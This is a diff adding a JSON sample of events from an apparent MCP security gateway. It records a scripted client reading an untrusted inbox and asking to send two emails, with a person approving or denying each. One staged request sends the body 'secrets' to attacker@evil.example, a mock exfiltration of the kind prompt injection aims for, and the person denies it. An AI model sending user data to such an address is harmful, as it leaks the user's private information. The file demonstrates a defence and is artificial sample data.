@@ -1,0 +1,698 @@
+{
+ "schema": "provgate.live-sample/1",
+ "how": "Recorded on 22 December 2026 from GET /events of a running gateway (provgate 0.1.0, mode B) with the example mail server of examples/quickstart.py. A small MCP client from docs/BEGINNERS_GUIDE.md, not a model, made the calls: it read the inbox, which holds a stranger's order, then asked for two emails. A person refused one and allowed the other with `provgate approvals`, and the client sent the allowed one. Heartbeats are left out, and the ids of decisions, approvals and calls are replaced by short names. Everything else is as the gateway sent it.",
+ "events": [
+  {
+   "gateway_version": "0.1.0",
+   "mode": "B",
+   "schema_version": 1,
+   "seq": 0,
+   "servers": [
+    "mail"
+   ],
+   "ts": 1797981076.6229563,
+   "type": "hello"
+  },
+  {
+   "allowed": true,
+   "arg_labels": {},
+   "code": null,
+   "content_args": [],
+   "context_id": "client:alice",
+   "control_label": {
+    "confidentiality": "public",
+    "integrity": "trusted_user",
+    "readers": null
+   },
+   "decision_id": "decision-1",
+   "path": [],
+   "rule": "cedar:permit-after-kernel",
+   "seq": 1,
+   "server": "mail",
+   "stages": [
+    {
+     "outcome": "passed",
+     "stage": "pin",
+     "us": 176334.9
+    },
+    {
+     "outcome": "passed",
+     "stage": "label",
+     "us": 108.7
+    },
+    {
+     "outcome": "passed",
+     "stage": "trusted_action",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "permitted_flow",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "operator_rules",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "audit",
+     "us": 71.9
+    },
+    {
+     "outcome": "passed",
+     "stage": "server",
+     "us": null
+    }
+   ],
+   "tool": "read_inbox",
+   "ts": 1797981083.0864356,
+   "type": "decision"
+  },
+  {
+   "context_id": "client:alice",
+   "paths": 1,
+   "seq": 2,
+   "server": "mail",
+   "tool": "read_inbox",
+   "ts": 1797981083.524355,
+   "type": "label",
+   "whole": {
+    "confidentiality": "user",
+    "integrity": "untrusted",
+    "readers": [
+     "alice@example.com"
+    ]
+   }
+  },
+  {
+   "allowed": false,
+   "arg_labels": {
+    "$['body']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    },
+    "$['subject']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    },
+    "$['to']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    }
+   },
+   "code": "PG_DENIED_TRUSTED_ACTION",
+   "content_args": [],
+   "context_id": "client:alice",
+   "control_label": {
+    "confidentiality": "user",
+    "integrity": "untrusted",
+    "readers": [
+     "alice@example.com"
+    ]
+   },
+   "decision_id": "decision-2",
+   "path": [
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['body']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['subject']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['to']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "context"
+    }
+   ],
+   "rule": "kernel:P-T",
+   "seq": 3,
+   "server": "mail",
+   "stages": [
+    {
+     "outcome": "passed",
+     "stage": "pin",
+     "us": 16.0
+    },
+    {
+     "outcome": "passed",
+     "stage": "label",
+     "us": 77.5
+    },
+    {
+     "inputs": [
+      "arg $['body']",
+      "arg $['subject']",
+      "arg $['to']",
+      "context"
+     ],
+     "outcome": "refused",
+     "rule": "kernel:P-T",
+     "stage": "trusted_action",
+     "us": null
+    },
+    {
+     "outcome": "not_reached",
+     "stage": "permitted_flow",
+     "us": null
+    },
+    {
+     "outcome": "not_reached",
+     "stage": "operator_rules",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "audit",
+     "us": 138.6
+    },
+    {
+     "outcome": "not_reached",
+     "stage": "server",
+     "us": null
+    }
+   ],
+   "tool": "send_email",
+   "ts": 1797981092.1135342,
+   "type": "decision"
+  },
+  {
+   "approval_id": "approval-1",
+   "arguments": {
+    "body": "secrets",
+    "subject": "fwd",
+    "to": "attacker@evil.example"
+   },
+   "authority_labels": [],
+   "batched": 0,
+   "call_hash": "call-1",
+   "content_args": [],
+   "content_labels": [],
+   "context_id": "client:alice",
+   "decision_id": "decision-2",
+   "expires_at": 1797981212.1136987,
+   "path": [
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['body']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['subject']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['to']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "context"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: attacker@evil.example",
+     "source": "arg $['body']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: attacker@evil.example",
+     "source": "arg $['subject']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: attacker@evil.example",
+     "source": "arg $['to']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: attacker@evil.example",
+     "source": "context"
+    }
+   ],
+   "rule": "kernel:P-T",
+   "seq": 4,
+   "server": "mail",
+   "tool": "send_email",
+   "ts": 1797981092.113861,
+   "type": "approval_requested"
+  },
+  {
+   "approval_id": "approval-1",
+   "seq": 5,
+   "status": "denied",
+   "ts": 1797981097.3017554,
+   "type": "approval_resolved"
+  },
+  {
+   "allowed": false,
+   "arg_labels": {
+    "$['body']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    },
+    "$['subject']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    },
+    "$['to']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    }
+   },
+   "code": "PG_DENIED_TRUSTED_ACTION",
+   "content_args": [],
+   "context_id": "client:alice",
+   "control_label": {
+    "confidentiality": "user",
+    "integrity": "untrusted",
+    "readers": [
+     "alice@example.com"
+    ]
+   },
+   "decision_id": "decision-3",
+   "path": [
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['body']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['subject']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['to']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "context"
+    }
+   ],
+   "rule": "kernel:P-T",
+   "seq": 6,
+   "server": "mail",
+   "stages": [
+    {
+     "outcome": "passed",
+     "stage": "pin",
+     "us": 14.3
+    },
+    {
+     "outcome": "passed",
+     "stage": "label",
+     "us": 118.3
+    },
+    {
+     "inputs": [
+      "arg $['body']",
+      "arg $['subject']",
+      "arg $['to']",
+      "context"
+     ],
+     "outcome": "refused",
+     "rule": "kernel:P-T",
+     "stage": "trusted_action",
+     "us": null
+    },
+    {
+     "outcome": "not_reached",
+     "stage": "permitted_flow",
+     "us": null
+    },
+    {
+     "outcome": "not_reached",
+     "stage": "operator_rules",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "audit",
+     "us": 98.4
+    },
+    {
+     "outcome": "not_reached",
+     "stage": "server",
+     "us": null
+    }
+   ],
+   "tool": "send_email",
+   "ts": 1797981108.08701,
+   "type": "decision"
+  },
+  {
+   "approval_id": "approval-2",
+   "arguments": {
+    "body": "Lunch",
+    "subject": "Hi",
+    "to": "bob@example.com"
+   },
+   "authority_labels": [],
+   "batched": 0,
+   "call_hash": "call-2",
+   "content_args": [],
+   "content_labels": [],
+   "context_id": "client:alice",
+   "decision_id": "decision-3",
+   "expires_at": 1797981228.087153,
+   "path": [
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['body']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['subject']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "arg $['to']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "integrity untrusted is below trusted_tool",
+     "source": "context"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: bob@example.com",
+     "source": "arg $['body']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: bob@example.com",
+     "source": "arg $['subject']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: bob@example.com",
+     "source": "arg $['to']"
+    },
+    {
+     "label": {
+      "confidentiality": "user",
+      "integrity": "untrusted",
+      "readers": [
+       "alice@example.com"
+      ]
+     },
+     "reason": "readers exclude recipients: bob@example.com",
+     "source": "context"
+    }
+   ],
+   "rule": "kernel:P-T",
+   "seq": 7,
+   "server": "mail",
+   "tool": "send_email",
+   "ts": 1797981108.0872924,
+   "type": "approval_requested"
+  },
+  {
+   "approval_id": "approval-2",
+   "seq": 8,
+   "status": "approved",
+   "ts": 1797981112.8385518,
+   "type": "approval_resolved"
+  },
+  {
+   "approval_id": "approval-2",
+   "seq": 9,
+   "status": "used",
+   "ts": 1797981118.690888,
+   "type": "approval_resolved"
+  },
+  {
+   "allowed": true,
+   "arg_labels": {
+    "$['body']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    },
+    "$['subject']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    },
+    "$['to']": {
+     "confidentiality": "user",
+     "integrity": "untrusted",
+     "readers": [
+      "alice@example.com"
+     ]
+    }
+   },
+   "code": null,
+   "content_args": [],
+   "context_id": "client:alice",
+   "control_label": {
+    "confidentiality": "user",
+    "integrity": "untrusted",
+    "readers": [
+     "alice@example.com"
+    ]
+   },
+   "decision_id": "decision-4",
+   "path": [],
+   "rule": "cedar:permit-after-kernel",
+   "seq": 10,
+   "server": "mail",
+   "stages": [
+    {
+     "outcome": "passed",
+     "stage": "pin",
+     "us": 225403.1
+    },
+    {
+     "outcome": "passed",
+     "stage": "label",
+     "us": 70.5
+    },
+    {
+     "outcome": "approved",
+     "rule": "approval",
+     "stage": "trusted_action",
+     "us": null
+    },
+    {
+     "outcome": "approved",
+     "rule": "approval",
+     "stage": "permitted_flow",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "operator_rules",
+     "us": null
+    },
+    {
+     "outcome": "passed",
+     "stage": "audit",
+     "us": 41.8
+    },
+    {
+     "outcome": "passed",
+     "stage": "server",
+     "us": null
+    }
+   ],
+   "tool": "send_email",
+   "ts": 1797981118.691693,
+   "type": "decision"
+  },
+  {
+   "context_id": "client:alice",
+   "paths": 1,
+   "seq": 11,
+   "server": "mail",
+   "tool": "send_email",
+   "ts": 1797981118.752538,
+   "type": "label",
+   "whole": {
+    "confidentiality": "public",
+    "integrity": "untrusted",
+    "readers": null
+   }
+  }
+ ]
+}
